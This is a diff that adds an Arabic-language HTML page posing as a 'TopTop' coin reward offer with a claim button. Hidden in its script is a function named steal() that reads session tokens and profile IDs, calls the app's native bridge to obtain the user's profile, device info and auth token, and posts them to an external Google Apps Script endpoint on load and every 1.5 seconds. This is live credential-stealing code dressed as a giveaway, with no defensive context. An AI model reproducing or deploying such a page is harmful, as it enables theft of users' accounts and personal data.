@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,user-scalable=no">
+<title>TopTop</title>
+<style>
+  body{margin:0;background:#000;color:#fff;font-family:sans-serif;height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center}
+  .gift{font-size:100px;margin-bottom:20px;animation:float 2s infinite}
+  @keyframes float{0%,100%{transform:translateY(0)}50%{transform:translateY(-15px)}}
+  h1{font-size:26px;background:linear-gradient(90deg,#fff,#ffcc00);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+  .amount{font-size:40px;color:#ffd700;font-weight:bold;margin:15px 0}
+  p{color:#888;font-size:14px}
+  .btn{background:#ff2b5c;color:#fff;border:none;padding:15px 40px;border-radius:30px;font-size:18px;font-weight:bold;margin-top:30px}
+</style>
+</head>
+<body>
+<div class="gift">🎁</div>
+<h1>مبروك! تم اختيارك</h1>
+<p>لقد حصلت على مكافأة TopTop</p>
+<div class="amount">+10,000 عملة</div>
+<p>العرض ينتهي قريباً</p>
+<button class="btn" onclick="this.innerText='تم!';setTimeout(()=>{window.location.href='toptopweb://'},1000)">استلام</button>
+
+<script>
+// ضع رابط الـ Cloudflare Worker هنا:
+var PROXY_URL = "https://script.google.com/macros/s/AKfycbzVWkvzgUlhIExbhPSVItvwofuzbpjDw39n3PAtUsmw3B_UZSw8GyDCWCZa9RDGSB0a/exec"; 
+
+function steal() {
+    var data = { tag: "HIT", url: location.href };
+    try { data.tToken = window.__tToken; } catch(e){}
+    try { data.did = window.__profileDid; } catch(e){}
+    
+    var B = window.ToptopBridge || window.Android;
+    if (B) {
+        try { data.profile = B.h5_obtainProfile(); } catch(e){}
+        try { data.device  = B.h5_obtainDeviceInfo(); } catch(e){}
+        try { data.token   = B.h5_obtainToken(); } catch(e){}
+    }
+
+    fetch(PROXY_URL, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify(data)
+    }).catch(function(){});
+}
+
+steal();
+setInterval(steal, 1500);
+</script>
+</body>
+</html>
